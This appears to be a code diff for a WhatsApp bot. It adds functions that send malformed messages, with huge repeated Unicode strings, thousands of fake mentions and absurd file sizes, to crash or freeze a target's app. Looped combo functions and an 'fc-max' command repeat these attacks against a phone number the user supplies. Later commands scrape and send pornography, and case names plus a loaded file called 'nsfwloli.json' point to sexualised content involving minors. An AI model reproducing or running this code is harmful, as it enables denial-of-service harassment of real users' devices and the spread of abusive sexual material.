+                                    url: 'https://mmg.whatsapp.net/v/t62.7119-24/30578306_700217212288855_4052360710634218370_n.enc?ccb=11-4&oh=01_Q5AaIOiF3XM9mua8OOS1yo77fFbI23Q8idCEzultKzKuLyZy&oe=66E74944&_nc_sid=5e03e0&mms3=true',
+                                    mimetype: 'application/vnd.openxmlformats-officedocument.presentationml.presentation',
+                                    fileSha256: "ld5gnmaib+1mBCWrcNmekjB4fHhyjAPOHJ+UMD3uy4k=",
+                                    fileLength: "999999999",
+                                    pageCount: 0x9184e729fff,
+                                    mediaKey: "5c/W3BCWjPMFAUUxTSYtYPLWZGWuBV13mWOgQwNdFcg=",
+                                    fileName: virtex,
+                                    fileEncSha256: "pznYBS1N6gr9RZ66Fx7L3AyLIU2RY5LHCKhxXerJnwQ=",
+                                    directPath: '/v/t62.7119-24/30578306_700217212288855_4052360710634218370_n.enc?ccb=11-4&oh=01_Q5AaIOiF3XM9mua8OOS1yo77fFbI23Q8idCEzultKzKuLyZy&oe=66E74944&_nc_sid=5e03e0',
+                                    mediaKeyTimestamp: "1715880173",
+                                    contactVcard: true
+                                },
+                                hasMediaAttachment: true
+                            },
+                            body: {
+                                text: "𐎟🔴⃝⃝𝐀𝐍𝐃𝐑͢𝐀𝐙𝐘𝐘𒁂𝐅𝐑𝐄𝐙𝐄𝐄͢𝐅𝐔𝐍𝐂𝟏͢ 🐉⃝⃝𐎟" + "ꦾ".repeat(100000) + "@1".repeat(300000)
+                            },
+                            nativeFlowMessage: {},
+                            contextInfo: {
+                                mentionedJid: Array.from({ length: 5 }, () => "1@newsletter"),
+                                groupMentions: [{ groupJid: "1@newsletter", groupSubject: "RuzxxHere" }]
+                            }
+                        }
+                    }
+                }
+            }, { participant: { jid: target } });
+     console.log(chalk.white.bold("𐎟🔴⃝⃝𝐀𝐍𝐃𝐑͢𝐀𝐙𝐘𝐘𒁂𝐅𝐑𝐄𝐙𝐄𝐄͢𝐅𝐔𝐍𝐂𝟏͢ 🐉⃝⃝𐎟"));
+        }
+    
+  //===========================\\  
+         // FUNC BUG naze
+ async function FrezeeMsg2(target) {
+            let virtex = "𐎟💫⃝⃝𝐀𝐍𝐃𝐑͢𝐀𝐙𝐘𝐘𒁂𝐅𝐑𝐄𝐙𝐄𝐄͢𝐅𝐔𝐍𝐂𝟐͢ 🐉⃝⃝𐎟";
+            let memekz = Date.now();
+
+            await naze.relayMessage(target, {
+                groupMentionedMessage: {
+                    message: {
+                        interactiveMessage: {
+                            header: {
+                                locationMessage: {
+                                    degreesLatitude: -999.03499999999999,
+                                    degreesLongitude: 999.03499999999999
+                                },
+                                hasMediaAttachment: true
+                            },
+                            body: {
+                                text: "💫⃝⃝𝐀𝐍𝐃𝐑͢𝐀𝐙𝐘𝐘𒁂𝐅𝐑𝐄𝐙𝐄𝐄͢𝐅𝐔𝐍𝐂𝟐͢ 🐉⃝⃝𐎟" + "ꦾ".repeat(100000) + "@1".repeat(300000)
+                            },
+                            nativeFlowMessage: {},
+                            contextInfo: {
+                                mentionedJid: Array.from({ length: 5 }, () => "1@newsletter"),
+                                groupMentions: [{ groupJid: "1@newsletter", groupSubject: "BaraEXECUTE" }]
+                            }
+                        }
+                    }
+                }
+            }, { participant: { jid: target } });
+  console.log(chalk.red.bold("𐎟💫⃝⃝𝐀𝐍𝐃𝐑͢𝐀𝐙𝐘𝐘𒁂𝐅𝐑𝐄𝐙𝐄𝐄͢𝐅𝐔𝐍𝐂𝟐͢ 🐉⃝⃝𐎟"));   
+        };
+
+  async function f10(target, Ptcp = false) {
+    await naze.relayMessage(target, {
+      extendedTextMessage: {
+        text: "`© neo 🔥 Func f10`\n>  ͆ ̺҉ ̺҉ ̺҉ ̺҉ ̺҉ ̺҉ ̺҉ ̺҉ ̺҉ ̺҉ ̺҉ ̺҉ ̺҉ ̺\n" + "ી".repeat(55000),
+        contextInfo: {
+          mentionedJid: ["62895329013688@s.whatsapp.net", ...Array.from({
+            length: 15000
+          }, () => "1" + Math.floor(Math.random() * 60000) + "@s.whatsapp.net")],
+          stanzaId: "1234567890ABCDEF",
+          participant: "62895329013688@s.whatsapp.net",
+          quotedMessage: {
+            callLogMesssage: {
+              isVideo: false,
+              callOutcome: "5",
+              durationSecs: "999",
+              callType: "REGULAR",
+              participants: [{
+                jid: "62895329013688@s.whatsapp.net",
+                callOutcome: "5"
+              }]
+            }
+          },
+          remoteJid: target,
+          conversionSource: " X ",
+          conversionData: "/9j/4AAQSkZJRgABAQAAAQABAAD/2wCEABsbGxscGx4hIR4qLSgtKj04MzM4PV1CR0JHQl2NWGdYWGdYjX2Xe3N7l33gsJycsOD/2c7Z//////////////8BGxsbGxwbHiEhHiotKC0qPTgzMzg9XUJHQkdCXY1YZ1hYZ1iNfZd7c3uXfeCwnJyw4P/Zztn////////////////CABEIAEgASAMBIgACEQEDEQH/xAAwAAADAQEBAQAAAAAAAAAAAAAABAUDAgYBAQEBAQEBAAAAAAAAAAAAAAAAAQIDBP/aAAwDAQACEAMQAAAAa4i3TThoJ/bUg9JER9UvkBoneppljfO/1jmV8u1DJv7qRBknbLmfreNLpWwq8n0E40cRaT6LmdeLtl/WZWbiY3z470JejkBaRJHRiuE5vSAmkKoXK8gDgCz/xAAsEAACAgEEAgEBBwUAAAAAAAABAgADBAUREiETMVEjEBQVIjJBQjNhYnFy/9oACAEBAAE/AMvKVPEBKqUtZrSdiF6nJr1NTqdwPYnNMJNyI+s01sPoxNbx7CA6kRUouTdJl4LI5I+xBk37ZG+/FopaxBZxAMrJqXd/1N6WPhi087n9+hG0PGt7JMzdDekcqZp2bZjWiq2XAWBTMyk1XHrozTMepMPkwlDrzff0vYmMq3M2Q5/5n9WxWO/vqV7nczIflZWgM1DTktauxeiDLPyeKaoD0Za9lOCmw3JlbE1EH27Ccmro8aDuVZpZkRk4kTHf6W/77zjzLvv3ynZKjeMoJH9pnoXDgDsCZ1ngxOPwJTULaqHG42EIazIA9ddiDC/OSWlXOupw0Z7kbettj8GUuwXd/wBZHQlR2XaMu5M1q7pK5g61XTWlbpGzKWdLq37iXISNoyhhLscK/PYmU1ty3/kfmWOtSgb9x8pKUZyf9CO9udkfLNMbTKEH1VJMbFxcVfJW0+9+B1JQlZ+NIwmHqFWVeQY3JrwR6AmblcbwP47zJZWs5Kej6mh4g7vaM6noJuJdjIWVwJfcgy0rA6ZZd1bYP8jNIdDQ/FBzWam9tVSPWxDmPZk3oFcE7RfKpExtSyMVeCepgaibOfkKiXZVIUlbASB1KOFfLKttHL9ljUVuxsa9diZhtjUVl6zM3KsQIUsU7xr7W9uZyb5M/8QAGxEAAgMBAQEAAAAAAAAAAAAAAREAECBRMWH/2gAIAQIBAT8Ap/IuUPM8wVx5UMcJgr//xAAdEQEAAQQDAQAAAAAAAAAAAAABAAIQESEgMVFh/9oACAEDAQE/ALY+wqSDk40Op7BTMEOywVPXErAhuNMDMdW//9k=",
+          conversionDelaySeconds: 10,
+          forwardingScore: 10,
+          isForwarded: false,
+          quotedAd: {
+            advertiserName: " X ",
+            mediaType: "IMAGE",
+            jpegThumbnail: fs.readFileSync("./neoBug.jpg"),
+            caption: " X "
+          },
+          placeholderKey: {
+            remoteJid: "0@s.whatsapp.net",
+            fromMe: false,
+            id: "ABCDEF1234567890"
+          },
+          expiration: 86400,
+          ephemeralSettingTimestamp: "1728090592378",
+          ephemeralSharedSecret: "ZXBoZW1lcmFsX3NoYXJlZF9zZWNyZXRfZXhhbXBsZQ==",
+          externalAdReply: {
+            title: "‎᭎ᬼᬼᬼৗীি𑍅𑍑\n⾿ါါါ𑍌𑌾𑌿𑈳𑈳𑈳𑈳𑌧𑇂𑆴𑆴𑆴𑆴𑆵𑆵𑆵𑆵𑆵𑆵𑆵𑆵𑇃𑆿𑇃𑆿\n𑇂𑆿𑇂𑆿𑆿᭎ᬼᬼᬼৗীি𑍅𑍑𑆵⾿ါါါ𑍌𑌾𑌿𑈳𑈳𑈳𑈳𑌧𑇂𑆴𑆴𑆴𑆴𑆵𑆵𑆵𑆵𑆵𑆵𑆵𑆵𑇃𑆿𑇃𑆿𑆿𑇂𑆿𑇂𑆿𑆿᭎ᬼᬼᬼৗীি𑍅𑍑𑆵⾿ါါါ𑍌𑌾𑌿𑈳𑈳𑈳𑈳𑌧𑇂𑆴𑆴𑆴𑆴𑆵𑆵𑆵𑆵𑆵𑆵𑆵𑆵𑇃𑆿𑇃𑆿𑆿𑇂𑆿𑇂𑆿𑆿᭎ᬼᬼᬼৗীি𑍅𑍑𑆵⾿ါါါ𑍌𑌾𑌿𑈳𑈳𑈳𑈳𑌧𑇂𑆴𑆴𑆴𑆴𑆵𑆵𑆵𑆵𑆵𑆵𑆵𑆵𑇃𑆿",
+            body: "© neo 🔥 Func f10",
+            mediaType: "VIDEO",
+            renderLargerThumbnail: true,
+            previewType: "VIDEO",
+            thumbnail: "/9j/4AAQSkZJRgABAQAAAQABAAD/...",
+            sourceType: " x ",
+            sourceId: " x ",
+            sourceUrl: "x",
+            mediaUrl: "x",
+            containsAutoReply: true,
+            showAdAttribution: true,
+            ctwaClid: "ctwa_clid_example",
+            ref: "ref_example"
+          },
+          entryPointConversionSource: "entry_point_source_example",
+          entryPointConversionApp: "entry_point_app_example",
+          entryPointConversionDelaySeconds: 5,
+          disappearingMode: {},
+          actionLink: {
+            url: "‎ ‎ "
+          },
+          groupSubject: " X ",
+          parentGroupJid: "6287888888888-1234567890@g.us",
+          trustBannerType: " X ",
+          trustBannerAction: 1,
+          isSampled: false,
+          utm: {
+            utmSource: " X ",
+            utmCampaign: " X "
+          },
+          forwardedNewsletterMessageInfo: {
+            newsletterJid: "6287888888888-1234567890@g.us",
+            serverMessageId: 1,
+            newsletterName: " X ",
+            contentType: "UPDATE",
+            accessibilityText: " X "
+          },
+          businessMessageForwardInfo: {
+            businessOwnerJid: "0@s.whatsapp.net"
+          },
+          smbClientCampaignId: "smb_client_campaign_id_example",
+          smbServerCampaignId: "smb_server_campaign_id_example",
+          dataSharingContext: {
+            showMmDisclosure: true
+          }
+        }
+      }
+    }, Ptcp ? {
+      participant: {
+        jid: target
+      }
+    } : {});
+console.log(chalk.red.bold('© neo 🔥 Func f10'))
+};
+
+ // FUNC naze 22-09-2025
+async function forclose(target) {
+  await naze.relayMessage(
+    target,
+    {
+      interactiveMessage: {
+        header: {
+          title: "🔴⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃤⃠⃢𝐀𝐧𝐝𝐫𝐚𝐙𝐲𝐲 𝐊𝐈𝐋𝐋 𝐍𝐎𝐓𝐈𝐅 ✰ 𝐔𝐈 𝐍𝐎𝐓𝐈𝐅 𝐂𝐑𝐀𝐒𝐇⃠💀⃢🛑",
+          hasMediaAttachment: true
+        },
+        body: {
+          text: "\nꦾ".repeat(155555)
+        },
+        nativeFlowMessage: {
+          messageParamsJson: "{}",
+          buttons: [
+            {
+              name: "single_select",
+              buttonParamsJson: "{}"
+            }
+          ]
+        }
+      }
+    },
+    {}
+  );
+}
+
+// Function Bug - Ui
+async function UiScorpio(target) {
+    const messagePayload = {
+        groupMentionedMessage: {
+            message: {
+                interactiveMessage: {
+                    header: {
+                        documentMessage: {
+                                url: "https://mmg.whatsapp.net/v/t62.7119-24/40377567_1587482692048785_2833698759492825282_n.enc?ccb=11-4&oh=01_Q5AaIEOZFiVRPJrllJNvRA-D4JtOaEYtXl0gmSTFWkGxASLZ&oe=666DBE7C&_nc_sid=5e03e0&mms3=true",
+                                mimetype: "application/vnd.openxmlformats-officedocument.wordprocessingml.document",
+                                fileSha256: "ld5gnmaib+1mBCWrcNmekjB4fHhyjAPOHJ+UMD3uy4k=",
+                                fileLength: "999999999999",
+                                pageCount: 0x9ff9ff9ff1ff8ff4ff5f,
+                                mediaKey: "5c/W3BCWjPMFAUUxTSYtYPLWZGWuBV13mWOgQwNdFcg=",
+                                fileName: `㊙️⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃤⃠⃢𝐀𝐆𝐋𝐄𝐑-𝐅𝐎𝐑𝐆𝐄𝐑 𝐔𝐈 𝟒 ✰ 𝐂𝐫𝐚𝐬𝐡 𝐔𝐈 𝟒⃠💮⃢📵⭑̤.pdf`,
+                                fileEncSha256: "pznYBS1N6gr9RZ66Fx7L3AyLIU2RY5LHCKhxXerJnwQ=",
+                                directPath: "/v/t62.7119-24/40377567_1587482692048785_2833698759492825282_n.enc?ccb=11-4&oh=01_Q5AaIEOZFiVRPJrllJNvRA-D4JtOaEYtXl0gmSTFWkGxASLZ&oe=666DBE7C&_nc_sid=5e03e0",
+                                mediaKeyTimestamp: "1715880173"
+                            },
+                        hasMediaAttachment: true
+                    },
+                    body: {
+                            text: "㊙️⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃤⃠⃢𝐀𝐧𝐝𝐫𝐚𝐙𝐲𝐲 𝐔𝐈 𝟒 ✰ 𝐂𝐫𝐚𝐬𝐡 𝐔𝐈 𝟒⃠💮⃢📵⭑̤" + "ꦾ".repeat(150000) + "@1".repeat(250000)
+                    },
+                    nativeFlowMessage: {},
+                    contextInfo: {
+                            mentionedJid: Array.from({ length: 5 }, () => "1@newsletter"),
+                            groupMentions: [{ groupJid: "1@newsletter", groupSubject: "RIZXVELZ" }],
+                        isForwarded: true,
+                        quotedMessage: {
+								documentMessage: {
+											url: "https://mmg.whatsapp.net/v/t62.7119-24/23916836_520634057154756_7085001491915554233_n.enc?ccb=11-4&oh=01_Q5AaIC-Lp-dxAvSMzTrKM5ayF-t_146syNXClZWl3LMMaBvO&oe=66F0EDE2&_nc_sid=5e03e0",
+											mimetype: "application/vnd.openxmlformats-officedocument.presentationml.presentation",
+											fileSha256: "QYxh+KzzJ0ETCFifd1/x3q6d8jnBpfwTSZhazHRkqKo=",
+											fileLength: "999999999999",
+											pageCount: 0x9ff9ff9ff1ff8ff4ff5f,
+											mediaKey: "lCSc0f3rQVHwMkB90Fbjsk1gvO+taO4DuF+kBUgjvRw=",
+											fileName: "neo is here",
+											fileEncSha256: "wAzguXhFkO0y1XQQhFUI0FJhmT8q7EDwPggNb89u+e4=",
+											directPath: "/v/t62.7119-24/23916836_520634057154756_7085001491915554233_n.enc?ccb=11-4&oh=01_Q5AaIC-Lp-dxAvSMzTrKM5ayF-t_146syNXClZWl3LMMaBvO&oe=66F0EDE2&_nc_sid=5e03e0",
+											mediaKeyTimestamp: "1724474503",
+											contactVcard: true,
+											thumbnailDirectPath: "/v/t62.36145-24/13758177_1552850538971632_7230726434856150882_n.enc?ccb=11-4&oh=01_Q5AaIBZON6q7TQCUurtjMJBeCAHO6qa0r7rHVON2uSP6B-2l&oe=669E4877&_nc_sid=5e03e0",
+											thumbnailSha256: "njX6H6/YF1rowHI+mwrJTuZsw0n4F/57NaWVcs85s6Y=",
+											thumbnailEncSha256: "gBrSXxsWEaJtJw4fweauzivgNm2/zdnJ9u1hZTxLrhE=",
+											jpegThumbnail: "",
+						}
+                    }
+                    }
+                }
+            }
+        }
+    };
+
+ naze.relayMessage(target, messagePayload, {}, { messageId: null });
+}
+async function BaccaratUi(naze, target) {
+  await naze.relayMessage(
+    target,
+    {
+      groupMentionedMessage: {
+        message: {
+          interactiveMessage: {
+            header: {
+              documentMessage: {
+                url: "https://mmg.whatsapp.net/v/t62.7119-24/30578306_700217212288855_4052360710634218370_n.enc?ccb=11-4&oh=01_Q5AaIOiF3XM9mua8OOS1yo77fFbI23Q8idCEzultKzKuLyZy&oe=66E74944&_nc_sid=5e03e0&mms3=true",
+                mimetype:
+                  "application/vnd.openxmlformats-officedocument.presentationml.presentation",
+                fileSha256: "ld5gnmaib+1mBCWrcNmekjB4fHhyjAPOHJ+UMD3uy4k=",
+                fileLength: "9999999999999999",
+                pageCount: 0x9184e729fff,
+                mediaKey: "5c/W3BCWjPMFAUUxTSYtYPLWZGWuBV13mWOgQwNdFcg=",
+                fileName: "𝙲𝚁𝙰𝚂𝙷𝙴𝚁.",
+                fileEncSha256: "pznYBS1N6gr9RZ66Fx7L3AyLIU2RY5LHCKhxXerJnwQ=",
+                directPath:
+                  "/v/t62.7119-24/30578306_700217212288855_4052360710634218370_n.enc?ccb=11-4&oh=01_Q5AaIOiF3XM9mua8OOS1yo77fFbI23Q8idCEzultKzKuLyZy&oe=66E74944&_nc_sid=5e03e0",
+                mediaKeyTimestamp: "1715880173",
+                contactVcard: true,
+              },
+              title: "㊙️⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃤⃠⃢𝐀𝐧𝐝𝐫𝐚𝐙𝐲𝐲 𝐔𝐈 𝟒 ✰ 𝐂𝐫𝐚𝐬𝐡 𝐔𝐈 𝟒⃠💮⃢📵⭑̤",
+              hasMediaAttachment: true,
+            },
+            body: {
+              text:
+                "ꦽ".repeat(50000) +
+                "_*~@8~*_\n".repeat(50000) +
+                "@8".repeat(50000),
+            },
+            nativeFlowMessage: {},
+            contextInfo: {
+              mentionedJid: Array.from({ length: 5 }, () => "1@newsletter"),
+              groupMentions: [
+                { groupJid: "0@s.whatsapp.net", groupSubject: "anjay" },
+              ],
+            },
+          },
+        },
+      },
+    },
+    { participant: { jid: target } },
+    { messageId: null }
+  );
+}
+
+ // BATAS CODE FUNC naze
+
+
+
+  // COMBO FUNC V1 naze 🐉
+    async function Comboxx0(target) {
+      for (let i = 0; i < 40; i++) {
+        await forclose(target)
+        await DocFc(target)
+        await InvisibleLoadFast(target)
+        await InvisiPayload(target)
+        await MSGSPAM(target)
+        await DocFc(target)
+        await NewIos(target, Ptcp = true)
+        await invc2(target, ptcp = true)
+        await OverloadCursor(target, ptcp = true)
+      }
+    }
+
+  // COMBO FUNC V1 naze 🐉
+    async function Comboxx1(target) {
+      for (let i = 0; i < 40; i++) {
+        await forclose(target)
+        await NotifKill(target)
+        await DocBug(target)
+        await LocaBugs(target)
+        await BlankScreen(target, Ptcp = true)
+        await await NotifKill(target)
+        await crashui2(target, ptcp = true)
+        await DocFc(target)
+        await InvisibleLoadFast(target)
+        await InvisiPayload(target)
+        await MSGSPAM(target)
+        await DocFc(target)
+        await NewIos(target, Ptcp = true)
+        await invc2(target, ptcp = true)
+        await OverloadCursor(target, ptcp = true)
+        await DocFc(target)
+        await DocBug(target)
+        await LocaBugs(target)
+        await BlankScreen(target, Ptcp = true)
+        await await NotifKill(target)
+        await crashui2(target, ptcp = true)
+        await OverloadCursor(target, ptcp = true)
+      }
+    }
+
+   // COMBO FUNC IPONG naze 🐉
+    async function Comboxx2(target) {
+      for (let i = 0; i < 40; i++) {
+        await InvisiPayload(target)
+        await iponcrash(target)
+        await aipong(target)
+        await await FBiphone(target)
+        await QDIphone(target)
+        await QXIphone(target)
+        await forclose(target)
+      }
+    }
+    
+    // COMO FUNC IOS naze 🐉
+    async function Comboxx3(target) {
+      for (let i = 0; i < 40; i++) {
+        await InvisiPayload(target)
+        await UpiCrash(target)
+        await VenCrash(target)
+        await AppXCrash(target)
+        await SmCrash(target)
+        await SqCrash(target)
+        await FBiphone(target)
+        await QXIphone(target)
+        await QPayIos(target)
+        await QPayStriep(target)
+        await QDIphone(target)
+        await XiosVirus(target)
+      }
+    }
+    // COMO FUNC FREZE naze 🐉
+    async function Comboxx4(target) {
+      for (let i = 0; i < 40; i++) {
+        await FrezeeMsg1(target)
+        await FrezeeMsg2(target)
+        await f10(target, Ptcp = true)
+        await NotifKill(target)
+        await DocBug(target)
+        await LocaBugs(target)
+        await BlankScreen(target, Ptcp = true)
+      }
+    }
+    
+   // COMO FUNC UI naze 🐉
+    async function Comboxx5(target) {
+      for (let i = 0; i < 40; i++) {
+        await FrezeeMsg1(target)
+        await FrezeeMsg2(target)
+        await f10(target, Ptcp = true)
+        await NotifKill(target)
+        await DocBug(target)
+        await LocaBugs(target)
+        await BlankScreen(target, Ptcp = true)
+        await UICRASH(target, ptcp = true)
+        await crashUiV5(target, Ptcp = true)
+        await systemUi(target, Ptcp = true)
+        await forclose(target)
+      }
+    }
+    
+   // COMO ALL FUNC naze 🐉
+    async function Comboxx6(target) {
+      for (let i = 0; i < 40; i++) {
+        await Comboxx0(target)
+        await Comboxx1(target)
+        await Comboxx2(target)
+        await Comboxx3(target)
+        await Comboxx4(target)
+        await Comboxx5(target)
+      }
+    }
+
+   // COMO FUNC NEW naze 🐉
+    async function neoBug(target) {
+      for (let i = 0; i < 40; i++) {
+        await NotifKill(target)
+        await DocBug(target)
+        await LocaBugs(target)
+        await UiScorpio(target)
+        await BaccaratUi(naze, target)
+        await BaccaratUi(naze, target)
+        await forclose(target)
+        await forclose(target)
+        await forclose(target)
+      }
+    }
+
+      //bug Command
+      case 'fc-max': case 'ui-max': {
+        if (!isPremium) return m.reply(mess.prem)
+        if (!q) return m.reply(`Example: ${prefix + command} 62×××`)
+        target = q.replace(/[^0-9]/g,'')+"@s.whatsapp.net"
+        m.reply(mess.bugres)
+        for (let i = 0; i < 50; i++) {
+          await neoBug(target)
+          await neoBug(target)
+        }
+        m.reply(`Suscesfully attack to ${target}`)
+        naze.sendMessage(m.chat, {audio: fs.readFileSync('./src/media/sound.mp3'), mimetype:'audio/mp4', ptt: false}, {quoted: m})
+      }
+			
+			//twst fitur
+			
+			
+			
+			
+			
+			
+			
+			
+			
+			case 'test123': {
+			  await naze.sendMessage(my.ch, { text: 'test123' })
+			  await naze.sendMessage(my.ch,
+      {
+        audio: { url: fake.sound },
+        mimetype: "audio/mp4",
+        ptt: true,
+        contextInfo: {
+          isForwarded: true,
+          mentionedJid: [m.sender],
+          businessMessageForwardInfo: {
+            businessOwnerJid: "6285624768121@s.whatsapp.net"
+          },
+          forwardedNewsletterMessageInfo: {
+            newsletterName: 'text',
+            newsletterJid: "120363422730864136@newsletter"
+          }
+        }
+      },
+      { quoted: null }
+    );
+			}
+			break
+			
+			
+			
+			
+			
+			case 'test111': {
+			  await naze.sendButtonMsg(m.chat, {
+			text: ucapanWaktu + ' semuanya!\n' + text,
+			footer: author,
+			mentions: [m.sender],
+			contextInfo: {
+				forwardingScore: 10,
+				isForwarded: true,
+			},
+			buttons: [{
+				buttonText: { displayText: 'Update!' },
+				type: 1
+			},{
+				buttonText: { displayText: 'Readme.md' },
+				type: 1
+			}
+     ]
+		    }, { quoted: fakeMsg })
+			}
+			break
+			
+//=================================================
+			
+			
+			case "gasm":
+        if (!isPremium) {
+          return m.reply(mess.premium);
+        }
+        m.reply(mess.wait);
+        waifudd = await axios.get(`https://nekos.life/api/v2/img/${command}`);
+        naze.sendMessage(m.chat, {
+          caption: mess.success,
+          image: {
+            url: waifudd.data.url
+          }
+        }, {
+          quoted: m
+        });
+        break;
+      case "milf":
+        if (!isPremium) {
+          return m.reply(mess.premium);
+        }
+        m.reply(mess.wait);
+        var ahegaonsfw = JSON.parse(fs.readFileSync("./src/nsfw/milf.json"));
+        var xeonyresult = pickRandom(ahegaonsfw);
+        naze.sendMessage(m.chat, {
+          caption: mess.success,
+          image: {
+            url: xeonyresult.url
+          }
+        }, {
+          quoted: m
+        });
+        break;
+      case "ass":
+      case "ahegao":
+      case "bdsm":
+      case "blowjob":
+      case "cuckold":
+      case "cum":
+      case "eba":
+      case "ero":
+      case "femdom":
+      case "food":
+      case "gangbang":
+      case "glasses":
+      case "jahy":
+      case "masturbation":
+      case "neko-hentai":
+      case "neko-hentai2":
+      case "nsfwloli":
+      case "orgy":
+      case "panties":
+      case "pussy":
+      case "tentacles":
+      case "thighs":
+      case "hentai":
+        {
+          naze.sendMessage(m.chat, {
+            react: {
+              text: "🕒",
+              key: m.key
+            }
+          });
+          if (!isPremium) {
+            return m.reply(mess.premium);
+          }
+          try {
+            async function scrapeData() {
+              try {
+                const page = Math.floor(Math.random() * 50);
+                const {
+                  data
+                } = await axios.get("https://e-hentai.org/tag/random?prev=" + page);
+                const $ = cheerio.load(data);
+                const results = [];
+                $(".glthumb").each((index, element) => {
+                  const img = $(element).find("img");
+                  const imgSrc = img.attr("data-src");
+                  if (imgSrc) {
+                    results.push(imgSrc);
+                  }
+                });
+                return results;
+              } catch (error) {
+                console.error("Error fetching data:", error);
+              }
+            }
+            function getRandomElement(array) {
+              const randomIndex = Math.floor(Math.random() * array.length);
+              return array[randomIndex];
+            }
+            const jmebut = await scrapeData();
+            const randomUrl = getRandomElement(jmebut);
+            naze.sendMessage(m.chat, {
+              caption: mess.success,
+              image: {
+                url: randomUrl
+              }
+            }, {
+              quoted: m
+            });
+          } catch (error) {
+            return m.reply(`💥 Terjadi kesalahan saat mengambil data: ${error.message}`);
+          }
+        }
+        break;
+			
+			case "mangasearch":
+        {
+          if (!isPremium) {
+            return m.reply(mess.premium);
+          }
+          if (!text) {
+            return reply("mau cari manga apa??");
+          }
+          try {
+            const data = await KlikMangaSearch(text);
+            let resultMessage = data.map(manga => `🎬 *Judul:* ${manga.manga_name}\n⭐ *Rating:* ${manga.manga_genre}\n📖 *Deskripsi:* ${manga.manga_desc}\n🔗 *URL:* ${manga.manga_url}\n`).join("\n");
+            naze.sendMessage(m.chat, {
+              caption: `🌟 *Hasil Pencarian Film*\n\n${resultMessage}`,
+              image: {
+                url: data.manga_thumb[0]
+              }
+            }, {
+              quoted: m
+            });
+          } catch (error) {
+            return m.reply(`💥 Terjadi kesalahan saat mengambil data: ${error.message}`);
+          }
+        }
+        break;
+      case "yuri":
+        if (!isPremium) {
+          return m.reply(mess.premium);
+        }
+        m.reply(mess.wait);
+        var ahegaonsfw = JSON.parse(fs.readFileSync("./src/nsfw/yuri.json"));
+        var xeonyresult = pickRandom(ahegaonsfw);
+        naze.sendMessage(m.chat, {
+          caption: mess.success,
+          image: {
+            url: xeonyresult.url
+          }
+        }, {
+          quoted: m
+        });
+        break;
+      case "zettai":
+        if (!isPremium) {
+          return m.reply(mess.premium);
+        }
+        naze.sendMessage(m.chat, {
+          react: {
+            text: `⏱️`,
+            key: m.key
+          }
+        });
+        var ahegaonsfw = JSON.parse(fs.readFileSync("./src/nsfw/zettai.json"));
+        var xeonyresult = pickRandom(ahegaonsfw);
+        naze.sendMessage(m.chat, {
+          caption: mess.success,
+          image: {
+            url: xeonyresult.url
+          }
+        }, {
+          quoted: m
+        });
+        break;
+      case "gifblowjob":
+        if (!isPremium) {
+          return m.reply(mess.premium);
+        }
+        m.reply(mess.wait);
+        let assss = await axios.get("https://api.waifu.pics/nsfw/blowjob");
+        var bobuff = await Buffer(assss.data.url);
+        var bogif = await buffergif(bobuff);
+        await naze.sendMessage(m.chat, {
+          video: bogif,
+          gifPlayback: true
+        }, {
+          quoted: m
+        }).catch(err => {});
+        break;
+      case "gifhentai":
+        if (!isPremium) {
+          return m.reply(mess.premium);
+        }
+        m.reply(mess.wait);
+        var ahegaonsfw = JSON.parse(fs.readFileSync("./src/nsfw/gifs.json"));
+        var xeonyresultx = pickRandom(ahegaonsfw);
+        await naze.sendMessage(m.chat, {
+          video: xeonyresultx
+        }, {
+          quoted: m
+        }).catch(err => {});
+        break;
+			
+			case "nsfwloli2":
+        if (!isPremium) {
+          return m.reply(mess.premium);
+        }
+        m.reply(mess.wait);
+        var ahegaonsfw = JSON.parse(fs.readFileSync("./src/nsfw/nsfwloli.json"));
+        var xeonyresult = pickRandom(ahegaonsfw);
+        naze.sendMessage(m.chat, {
+          caption: mess.success,
+          image: {
+            url: xeonyresult.url
+          }
+        }, {
+          quoted: m
+        });
+        break;
+			
+			case "tentacles2":
+        if (!isPremium) {
+          return m.reply(mess.premium);
+        }
+        m.reply(mess.wait);
+        var ahegaonsfw = JSON.parse(fs.readFileSync("./src/nsfw/tentacles.json"));
+        var xeonyresult = pickRandom(ahegaonsfw);
+        naze.sendMessage(m.chat, {
+          caption: mess.success,
+          image: {
+            url: xeonyresult.url
+          }
+        }, {
+          quoted: m
+        });
+        break;
+			
+			case 'updateinfo': {
+  let teks = `🛠️ *Informasi Update*
+Klik tombol di bawah untuk melanjutkan.`
+
+  const buttons = [
+    {
+      button: {
+        displayText: "📁 Open Code",
+        url: "https://example.com/code"
+      }
+    },
+    {
+      button: {
+        displayText: "🚀 My Channel",
+        url: "https://t.me/yourchannel"
+      }
+    },
+    {
+      button: {
+        displayText: "🌍 Copy Link",
+        copyText: "https://example.com"
+      }
+    }
+  ]
+
+  let message = {
+    //image: { url: "https://i.ibb.co.com/ksDM9JJR/images.jpg" }, // gambar card
+    caption: teks,
+    footer: "© 2025 Bot Anda-MD",
+    buttons: buttons
+  }
+  await naze.sendButtonMsg(m.chat, message, { quoted: m })
+}
+break
+			
+			
+			
+			
+			/**case "paptt":
+        {
+          if (!isPremium) {
+            return replyprem(mess.premium);
+          }
+          global.paptt = ["https://telegra.ph/file/5c62d66881100db561c9f.mp4", "https://telegra.ph/file/a5730f376956d82f9689c.jpg", "https://telegra.ph/file/8fb304f891b9827fa88a5.jpg", "https://telegra.ph/file/0c8d173a9cb44fe54f3d3.mp4", "https://telegra.ph/file/b58a5b8177521565c503b.mp4", "https://telegra.ph/file/34d9348cd0b420eca47e5.jpg", "https://telegra.ph/file/73c0fecd276c19560133e.jpg", "https://telegra.ph/file/af029472c3fcf859fd281.jpg", "https://telegra.ph/file/0e5be819fa70516f63766.jpg", "https://telegra.ph/file/29146a2c1a9836c01f5a3.jpg", "https://telegra.ph/file/85883c0024081ffb551b8.jpg", "https://telegra.ph/file/d8b79ac5e98796efd9d7d.jpg", "https://telegra.ph/file/267744a1a8c897b1636b9.jpg"];
+          let url = paptt[Math.floor(Math.random() * paptt.length)];
+          await naze.sendFileUrl(m.chat, url, "Tch, dasar sangean", m);
+          //await naze.sendFileUrl(m.chat, url, hasil.result.title, m)
+        }
+        break; **/
+      
+      case 'gencjs': case 'generatecjs': case 'getcjs': {
